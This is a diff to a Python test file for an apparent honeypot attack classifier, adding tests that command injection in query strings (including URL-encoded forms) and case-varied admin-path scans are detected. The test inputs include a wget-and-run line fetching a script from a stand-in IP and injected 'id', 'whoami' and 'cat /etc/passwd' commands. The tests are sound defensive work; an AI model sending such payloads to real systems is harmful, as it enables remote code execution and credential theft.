@@ -86,11 +86,13 @@ def _ssh_event(username: str = "guest", password: str = "guest") -> AttackEvent:
     )
 
 
-def _http_event(path: str = "/", body: str | None = None) -> AttackEvent:
+def _http_event(path: str = "/", body: str | None = None, query: str | None = None) -> AttackEvent:
     """HTTP イベントを生成するヘルパー."""
     raw: dict[str, object] = {"path": path, "method": "GET"}
     if body is not None:
         raw["body_preview"] = body
+    if query is not None:
+        raw["query"] = query
     return AttackEvent(
         source_ip="203.0.113.2",
         source_port=54321,
@@ -109,6 +111,44 @@ def test_command_injection_detected(classifier: AttackClassifier) -> None:
     event = _http_event(path="/api?cmd=ls;cat /etc/passwd")
     result = classifier.classify(event, IPContext())
     assert result.attack_type == ATTACK_COMMAND_INJECTION
+
+
+def test_command_injection_in_query(classifier: AttackClassifier) -> None:
+    """クエリ文字列（path とは別に記録される）内のコマンドも検出する（修正 spec 7.03）."""
+    event = _http_event(path="/shell", query="cd+/tmp;wget+http://203.0.113.9/x.sh;sh+x.sh")
+    result = classifier.classify(event, IPContext())
+    assert result.attack_type == ATTACK_COMMAND_INJECTION
+
+
+@pytest.mark.parametrize(
+    "query",
+    [
+        "cmd=%3Bid",  # ;（%3B）
+        "x=%7C%20sh",  # |（%7C）
+        "x=%24%28whoami%29",  # $(（%24%28）
+        "c=ls+-la%3Bcat+%2Fetc%2Fpasswd",  # + は空白、%3B は ;
+    ],
+)
+def test_command_injection_in_url_encoded_query(classifier: AttackClassifier, query: str) -> None:
+    """URL エンコードされたクエリも、デコードして検査する."""
+    result = classifier.classify(_http_event(path="/", query=query), IPContext())
+    assert result.attack_type == ATTACK_COMMAND_INJECTION
+
+
+def test_harmless_query_is_not_command_injection(classifier: AttackClassifier) -> None:
+    result = classifier.classify(_http_event(path="/", query="page=2&sort=asc"), IPContext())
+    assert result.attack_type != ATTACK_COMMAND_INJECTION
+
+
+@pytest.mark.parametrize("path", ["/ADMIN", "/Admin/login", "/WP-ADMIN/", "/Wp-Admin/setup.php"])
+def test_http_scan_ignores_case(classifier: AttackClassifier, path: str) -> None:
+    """http_scan のパス判定は大文字・小文字を区別しない（修正 spec 2.03）.
+
+    応答側（_determine_response）は小文字にして比べるため、/WP-ADMIN/ にも 401 を返す。
+    分類側も同じにしないと、大文字にするだけで http_scan を避けられる。
+    """
+    result = classifier.classify(_http_event(path=path), IPContext())
+    assert result.attack_type == ATTACK_HTTP_SCAN
 
 
 def test_command_injection_in_body(classifier: AttackClassifier) -> None:
